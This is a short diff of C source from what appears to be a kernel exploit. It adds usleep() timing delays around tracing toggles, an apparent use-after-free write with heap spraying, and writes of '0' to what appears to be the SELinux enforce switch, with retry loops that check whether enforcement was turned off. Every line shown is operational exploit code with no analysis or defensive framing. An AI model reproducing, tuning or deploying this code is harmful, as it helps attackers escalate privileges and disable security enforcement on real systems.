@@ -1702,11 +1702,15 @@ static int wait_child_main(void) {
             }
             open_ok = 1;
             trace_reset();
+            usleep(10000);
             trace_wr(TR_PATH "/tracing_on", "1");
+            usleep(10000);
             (void)!write(efd, "0", 1);
             close(efd);
             efd = -1;
+            usleep(30000);
             trace_wr(TR_PATH "/tracing_on", "0");
+            usleep(5000);
             post_enf = selinux_enforce_now();
             tb = malloc(TRACE_BUF_BYTES);
             if (tb) {
@@ -1760,6 +1764,7 @@ b_report:
             if (ef >= 0) {
                 (void)!write(ef, "0", 1);
                 close(ef);
+                usleep(20000);
             }
             enf = (uint32_t)selinux_enforce_now();
             printf("[child] avc retry enforce=%u\n", enf);
@@ -2279,6 +2284,7 @@ int main(int argc, char **argv) {
             for (int t = 0; t < 4 && !avc_ok; t++) {
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
                 spray_drain();
+                usleep(50000);
                 if (write(go, "R", 1) != 1)
                     break;
                 if (read_full(st, &enf, sizeof(enf)) != 0)
